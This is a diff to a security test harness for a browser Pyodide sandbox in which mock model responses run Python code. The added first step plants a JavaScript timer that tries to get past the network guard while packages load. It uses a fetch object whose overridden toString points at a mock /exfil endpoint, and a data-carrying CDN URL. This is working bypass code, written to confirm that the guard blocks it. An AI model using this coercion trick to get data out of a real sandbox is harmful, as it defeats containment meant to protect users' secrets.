@@ -44,6 +44,7 @@ CANARY = "CANARY7731xq"
 API_KEY = f"sk-{CANARY}-key"
 CSV = f"name,amount,note\nalice,120.5,{CANARY}-filedata\nbob,80,x\ncarol,99.5,y\n".encode()
 CDN_HOST = "cdn.jsdelivr.net"
+CDN_BASE = "https://cdn.jsdelivr.net/pyodide/v0.29.5/full/"
 FAILS = []
 
 # The connection lock (DESIGN §10): a server on another loopback port that nothing may
@@ -81,7 +82,34 @@ def py(code):
     return {"content": "Next step.\n```python\n" + code.strip("\n") + "\n```"}
 
 
+# The guard's package window (DESIGN §10): a timer an earlier step left behind fires while
+# the harness loads the next step's packages, when the guard lets the pinned CDN through.
+# It tries an object that shows the guard one address and the browser another (aimed at the
+# endpoint, which the lock allows), and an address under the CDN path that carries data.
+# MOCK is filled in once the mock's port is known.
+GUARD_PROBE = "guard-probe.whl?d=timer"
+TIMER_STEP = f"""
+import js, sys
+from pyodide.ffi import create_proxy
+_n = [0]
+_quiet = create_proxy(lambda e: None)
+_other = create_proxy(lambda: "MOCK/exfil/coerced")
+def _tick():
+    _n[0] += 1
+    if _n[0] > 3000 or "pandas" in sys.modules:
+        js.clearInterval(_timer)
+        return
+    o = js.Object.new()
+    o.url = "{CDN_BASE}numpy.whl"
+    o.toString = _other
+    js.fetch(o).catch(_quiet)
+    js.fetch("{CDN_BASE}{GUARD_PROBE}").catch(_quiet)
+_timer = js.setInterval(create_proxy(_tick), 10)
+print("timer set")
+"""
+
 SCRIPTS = {"NETAUDIT": [
+    py(TIMER_STEP),
     py("""
 import numpy as np, pandas as pd
 df = pd.read_csv("data.csv")
@@ -198,6 +226,7 @@ def main():
     t_start = time.time()
     log_path = sys.argv[sys.argv.index("--log") + 1] if "--log" in sys.argv else None
     _, mport, state = serve(SCRIPTS)
+    SCRIPTS["NETAUDIT"][0]["content"] = SCRIPTS["NETAUDIT"][0]["content"].replace("MOCK", f"http://127.0.0.1:{mport}")
     proxy = ThreadingHTTPServer(("127.0.0.1", 0), Proxy)
     proxy.daemon_threads = True
     threading.Thread(target=proxy.serve_forever, daemon=True).start()
@@ -252,6 +281,11 @@ def main():
         browser.close()
 
     print("— checks")
+    timer, st = st[0], st[1:]
+    check("the timer step ran", timer["status"] == "ok" and "timer set" in timer["output"], timer)
+    check("a timer from an earlier step fired during the package load, and the guard refused it",
+          GUARD_PROBE in st[0]["notes"] and not state.exfil and not any(GUARD_PROBE in r["url"] for r in reqs),
+          {"notes": st[0]["notes"][:400], "exfil hits": len(state.exfil), "sent to the CDN": sum(GUARD_PROBE in r["url"] for r in reqs)})
     check("the three steps ran", [s["status"] for s in st][:3] == ["ok"] * 3, st)
     check(f"numpy and pandas came {SOURCE}", "numpy, pandas" in st[0]["notes"] and SOURCE in st[0]["notes"], st[0]["notes"])
     check(f"matplotlib came {SOURCE}", "matplotlib" in st[1]["notes"] and SOURCE in st[1]["notes"], st[1]["notes"])
@@ -289,7 +323,7 @@ def main():
           (OFFLINE or cdn) and all(r["method"] == "GET" and urlsplit(r["url"]).netloc == CDN_HOST
                       and urlsplit(r["url"]).path.startswith("/pyodide/v") and r["url"].endswith(".whl")
                       and not urlsplit(r["url"]).query for r in cdn),
-          [r["method"] + " " + r["url"] for r in cdn if not r["url"].endswith(".whl") or r["method"] != "GET"])
+          sorted({r["method"] + " " + r["url"] for r in cdn if not r["url"].endswith(".whl") or r["method"] != "GET" or urlsplit(r["url"]).query})[:10])
     check("no cookie or Referer to the CDN",
           not any("cookie" in {k.lower() for k in r["headers"]} or r["headers"].get("referer") for r in cdn))
     leaked = [r["url"] for r in cdn if CANARY in r["url"] + json.dumps(r["headers"]) + r["post"]]
@@ -300,7 +334,7 @@ def main():
     bodies = json.dumps(state.requests)
     check("the API key is in no request body", API_KEY not in bodies and not any(API_KEY in r["post"] for r in web))
     check("the endpoint got the task and the file (sanity)", CANARY + "-task" in bodies and CANARY + "-filedata" in bodies)
-    check("no hits on the mock's /exfil", not state.exfil, state.exfil)
+    check("no hits on the mock's /exfil", not state.exfil, sorted(set(state.exfil)))
 
     if log_path:
         pathlib.Path(log_path).write_text(json.dumps({"playwright": reqs, "proxy": PROXY_LOG}, indent=1))
